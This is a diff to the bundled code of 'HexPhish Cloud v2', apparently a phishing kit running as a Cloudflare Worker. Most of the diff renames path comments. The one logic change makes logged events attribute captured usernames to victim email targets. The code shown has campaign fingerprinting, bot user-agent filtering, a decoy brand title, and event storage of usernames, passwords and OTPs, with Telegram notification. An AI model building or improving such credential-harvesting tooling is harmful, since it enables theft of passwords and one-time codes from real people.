@@ -1,4 +1,4 @@
-/* HexPhish Cloud v2 — generated single-file bundle. Source: cloudflare/worker.js + cloudflare/lib/*.js */
+/* HexPhish Cloud v2 — generated single-file bundle. Source: worker.js + lib/*.js */
 var __defProp = Object.defineProperty;
 var __getOwnPropNames = Object.getOwnPropertyNames;
 var __esm = (fn, res, err) => function __init() {
@@ -14,7 +14,7 @@ var __export = (target, all) => {
     __defProp(target, name, { get: all[name], enumerable: true });
 };
 
-// cloudflare/lib/util.js
+// lib/util.js
 var util_exports = {};
 __export(util_exports, {
   BOT_UA_RE: () => BOT_UA_RE,
@@ -289,7 +289,7 @@ function encodeForm(obj) {
 }
 var PIXEL_B64, SECURITY_HEADERS, esc, BOT_UA_RE;
 var init_util = __esm({
-  "cloudflare/lib/util.js"() {
+  "lib/util.js"() {
     PIXEL_B64 = "R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7";
     SECURITY_HEADERS = {
       "X-Content-Type-Options": "nosniff",
@@ -314,7 +314,7 @@ var init_util = __esm({
   }
 });
 
-// cloudflare/lib/pages.js
+// lib/pages.js
 function fpScript(campaign, target, variant) {
   const cfg = JSON.stringify({ c: campaign, u: target, v: variant }).replace(/</g, "\\u003c");
   return `<script>
@@ -648,7 +648,7 @@ function renderErrorPage(settings, title = "Service unavailable", message = "Thi
 }
 var MANIFEST, ICON_SVG, SERVICE_WORKER;
 var init_pages = __esm({
-  "cloudflare/lib/pages.js"() {
+  "lib/pages.js"() {
     init_util();
     MANIFEST = {
       name: "HexPhish Console",
@@ -714,10 +714,10 @@ self.addEventListener("fetch", (event) => {
   }
 });
 
-// cloudflare/lib/app_css.js
+// lib/app_css.js
 var APP_CSS;
 var init_app_css = __esm({
-  "cloudflare/lib/app_css.js"() {
+  "lib/app_css.js"() {
     APP_CSS = `
 * { box-sizing: border-box; }
 html, body { margin: 0; background: #0d1117; color: #e6edf3; font-family: "Segoe UI", system-ui, -apple-system, Roboto, sans-serif; -webkit-tap-highlight-color: transparent; }
@@ -841,10 +841,10 @@ table.rep th { color: #8b949e; font-weight: 600; font-size: 11px; text-transform
   }
 });
 
-// cloudflare/lib/app_js.js
+// lib/app_js.js
 var APP_JS;
 var init_app_js = __esm({
-  "cloudflare/lib/app_js.js"() {
+  "lib/app_js.js"() {
     APP_JS = String.raw`(function () {
   "use strict";
   var params = new URLSearchParams(location.search);
@@ -1626,7 +1626,7 @@ var init_app_js = __esm({
   }
 });
 
-// cloudflare/lib/admin.js
+// lib/admin.js
 var admin_exports = {};
 __export(admin_exports, {
   ADMIN_CSS: () => ADMIN_CSS,
@@ -1920,7 +1920,7 @@ function adminShell() {
 }
 var ADMIN_JS, ADMIN_CSS, SW_JS;
 var init_admin = __esm({
-  "cloudflare/lib/admin.js"() {
+  "lib/admin.js"() {
     init_app_css();
     init_app_js();
     init_pages();
@@ -1930,10 +1930,10 @@ var init_admin = __esm({
   }
 });
 
-// cloudflare/worker.js
+// worker.js
 init_util();
 
-// cloudflare/lib/db.js
+// lib/db.js
 init_util();
 var DEFAULT_SETTINGS = {
   site_title: "Northwind Connect",
@@ -2076,8 +2076,13 @@ async function saveSettings(env, patch) {
   }
   if (statements.length) await env.DB.batch(statements);
 }
+var EMAIL_RE = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
 async function logEvent(env, request, row) {
   const cf = request.cf || {};
+  const targetValue = clamp(
+    row.target || (EMAIL_RE.test(String(row.username || "").trim()) ? String(row.username).trim() : ""),
+    300
+  );
   const ip = clamp(row.ip || clientIp(request), 64);
   const ua = clamp(row.user_agent || request.headers.get("User-Agent") || "", 1024);
   const referer = clamp(row.referer || request.headers.get("Referer") || "", 2048);
@@ -2101,7 +2106,7 @@ async function logEvent(env, request, row) {
   ).bind(
     row.kind,
     clamp(row.campaign || "", 300),
-    clamp(row.target || "", 300),
+    targetValue,
     username,
     password,
     ip,
@@ -2121,7 +2126,7 @@ async function logEvent(env, request, row) {
     id: result?.meta?.last_row_id ?? null,
     kind: row.kind,
     campaign: clamp(row.campaign || "", 300),
-    target: clamp(row.target || "", 300),
+    target: targetValue,
     username: clamp(row.username || "", 2e3),
     password: clamp(row.password || "", 2e3),
     otp: clamp(row.otp || "", 200),
@@ -2267,7 +2272,7 @@ async function checkRateLimit(env, key, limit, windowSec = 60) {
   return { allowed: count <= max, count, limit: max };
 }
 
-// cloudflare/lib/notify.js
+// lib/notify.js
 init_util();
 var NOTIFY_TIMEOUT_MS = 8e3;
 async function postJson(url, body, headers = {}) {
@@ -2470,7 +2475,7 @@ async function handleTelegramUpdate(env, update, secretHeader) {
   }
 }
 
-// cloudflare/worker.js
+// worker.js
 init_pages();
 init_admin();
 var EVENT_SELECT = "SELECT id, created_at, kind, campaign, target, username, password, ip, country, city, user_agent, referer, source, raw, otp, variant, fp, meta, encrypted FROM events";
@@ -3179,7 +3184,7 @@ var worker_default = {
       if (guard) return guard;
       const campaign = url.searchParams.get("campaign") || "";
       const targets = await listTargets(env, campaign);
-      const eventRows = campaign ? await env.DB.prepare("SELECT target, kind, COUNT(*) AS n FROM events WHERE campaign = ? GROUP BY target, kind").bind(campaign).all() : await env.DB.prepare("SELECT campaign, target, kind, COUNT(*) AS n FROM events GROUP BY campaign, target, kind").all();
+      const eventRows = campaign ? await env.DB.prepare("SELECT CASE WHEN target != '' THEN target ELSE username END AS target, kind, COUNT(*) AS n FROM events WHERE campaign = ? GROUP BY target, kind").bind(campaign).all() : await env.DB.prepare("SELECT campaign, CASE WHEN target != '' THEN target ELSE username END AS target, kind, COUNT(*) AS n FROM events GROUP BY campaign, target, kind").all();
       const map = {};
       for (const row of eventRows.results || []) {
         const key = (campaign ? "" : row.campaign + "\0") + row.target;
